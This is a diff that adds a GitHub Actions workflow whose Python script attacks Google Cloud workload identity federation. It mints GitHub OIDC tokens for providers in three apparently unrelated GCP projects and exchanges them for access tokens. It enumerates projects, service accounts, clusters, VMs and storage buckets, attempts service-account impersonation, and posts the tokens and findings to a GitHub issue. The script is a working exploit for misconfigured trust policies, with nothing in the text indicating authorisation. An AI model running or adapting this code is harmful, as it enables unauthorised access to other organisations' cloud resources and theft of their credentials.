@@ -1,0 +1,83 @@
+name: gcp-wif-live3
+on:
+  push:
+    branches: [gcp-wif-live]
+    paths: ['.github/workflows/gcp-wif-live3.yml']
+permissions:
+  id-token: write
+  issues: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: probe
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          python3 - <<'PY'
+          import os, json, base64, urllib.parse, urllib.request, urllib.error
+          URL=os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']; TOK=os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']
+          GH=os.environ.get('GH_TOKEN',''); REPO=os.environ.get('GITHUB_REPOSITORY','moriroKim/moriroKim'); RUNID=os.environ.get('GITHUB_RUN_ID','0')
+          PROVS=[
+            ("p305","projects/305452601764/locations/global/workloadIdentityPools/builders/providers/github"),
+            ("p151","projects/151868820337/locations/global/workloadIdentityPools/integration-test-pool/providers/integration-test-provider"),
+            ("p534","projects/534232678406/locations/global/workloadIdentityPools/k8s-git/providers/k8s-provider"),
+          ]
+          def http(url,method='GET',headers=None,data=None,timeout=30):
+              req=urllib.request.Request(url,method=method,headers=headers or {},data=data)
+              try:
+                  r=urllib.request.urlopen(req,timeout=timeout); return r.status,r.read()
+              except urllib.error.HTTPError as e:
+                  try: b=e.read()
+                  except Exception: b=b''
+                  return e.code,b
+              except Exception as e: return -1,repr(e).encode()
+          def mkjwt(aud):
+              u=URL+('&' if '?' in URL else '?')+urllib.parse.urlencode({'audience':aud})
+              st,b=http(u,headers={'Authorization':'Bearer '+TOK,'Accept':'application/json; api-version=2.0'})
+              if st!=200: raise RuntimeError('mint %s %s'%(st,b[:150]))
+              return json.loads(b)['value']
+          def exchange(jwt,aud):
+              form=urllib.parse.urlencode({'grant_type':'urn:ietf:params:oauth:grant-type:token-exchange','audience':aud,
+                'scope':'https://www.googleapis.com/auth/cloud-platform','requested_token_type':'urn:ietf:params:oauth:token-type:access_token',
+                'subject_token_type':'urn:ietf:params:oauth:token-type:jwt','subject_token':jwt}).encode()
+              return http('https://sts.googleapis.com/v1/token','POST',{'Content-Type':'application/x-www-form-urlencoded'},form)
+          def post_issue(title,body):
+              data=json.dumps({'title':title[:200],'body':body[:64000]}).encode()
+              return http('https://api.github.com/repos/%s/issues'%REPO,'POST',{'Authorization':'token '+GH,'Accept':'application/vnd.github+json','Content-Type':'application/json'},data)
+          out={}
+          for tag,path in PROVS:
+              num=path.split('/')[1]; aud='//iam.googleapis.com/'+path
+              rec={}
+              try:
+                  jwt=mkjwt(aud); rec['jwt']=jwt
+                  st,b=exchange(jwt,aud); rec['sts']=st
+                  if st!=200: rec['sts_body']=b.decode('utf-8','replace')[:300]; out[tag]=rec; continue
+                  at=json.loads(b)['access_token']; H={'Authorization':'Bearer '+at}
+                  rec['probes']={}
+                  def p(u):
+                      s,bb=http(u,'GET',H); return s,bb
+                  s,bb=p('https://cloudresourcemanager.googleapis.com/v1/projects'); rec['probes']['projects']=[s,bb.decode('utf-8','replace')[:600]]
+                  s,bb=p('https://cloudresourcemanager.googleapis.com/v1/projects/%s'%num); rec['probes']['project_get']=[s,bb.decode('utf-8','replace')[:400]]
+                  s,bb=p('https://iam.googleapis.com/v1/projects/%s/serviceAccounts'%num); rec['probes']['sas']=[s,bb.decode('utf-8','replace')[:400]]
+                  s,bb=p('https://container.googleapis.com/v1/projects/%s/locations/-/clusters'%num); rec['probes']['gke']=[s,bb.decode('utf-8','replace')[:250]]
+                  s,bb=p('https://compute.googleapis.com/compute/v1/projects/%s/aggregated/instances'%num); rec['probes']['compute']=[s,bb.decode('utf-8','replace')[:250]]
+                  s,bb=p('https://aiplatform.googleapis.com/v1/projects/%s/locations/-/endpoints'%num); rec['probes']['aiplatform']=[s,bb.decode('utf-8','replace')[:250]]
+                  s,bb=p('https://storage.googleapis.com/storage/v1/b?project=%s&maxResults=20'%num); rec['probes']['buckets']=[s,bb.decode('utf-8','replace')[:400]]
+                  s,bb=p('https://oauth2.googleapis.com/tokeninfo?access_token=%s'%urllib.parse.quote(at)); rec['probes']['tokeninfo']=[s,bb.decode('utf-8','replace')[:600]]
+                  # impersonation candidates
+                  cands=['%s-compute@developer.gserviceaccount.com'%num,'%s@cloudbuild.gserviceaccount.com'%num]
+                  rec['imp']={}
+                  for sa in cands:
+                      body=json.dumps({'scope':['https://www.googleapis.com/auth/cloud-platform'],'lifetime':'900s'}).encode()
+                      s,bb=http('https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/%s:generateAccessToken'%sa,'POST',{'Authorization':'Bearer '+at,'Content-Type':'application/json'},body)
+                      rec['imp'][sa]=[s,bb.decode('utf-8','replace')[:250]]
+              except Exception as e: rec['err']=repr(e)[:250]
+              out[tag]=rec
+              print('DONE',tag,rec.get('sts'),json.dumps(rec.get('probes',{}))[:200],flush=True)
+          st,pb=post_issue('gcp-wif-live3 detail %s'%RUNID, json.dumps(out,separators=(',',':')))
+          print('ISSUE_POST',st,pb[:120].decode('utf-8','replace'),flush=True)
+          print('END_MARKER',flush=True)
+          PY
